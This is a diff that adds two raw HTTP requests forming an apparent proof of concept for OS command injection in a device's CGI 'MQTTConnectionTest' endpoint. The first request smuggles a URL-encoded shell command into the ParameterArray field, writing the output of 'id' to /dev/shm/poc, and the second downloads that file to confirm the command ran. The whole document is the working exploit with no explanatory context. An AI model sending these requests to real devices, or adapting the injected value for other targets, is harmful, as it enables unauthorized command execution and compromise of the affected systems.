@@ -1,0 +1,7 @@
+GET /CGI?RestApi=MQTTConnectionTest&ParameterArray=127.0.0.1%3Bid%3E%2Fdev%2Fshm%2Fpoc%3B%241888%24cli%24%24%24%24 HTTP/1.1
+Host: <host>
+Connection: close
+
+[Step 2] GET /DownloadFile/poc HTTP/1.1
+Host: <host>
+Connection: close
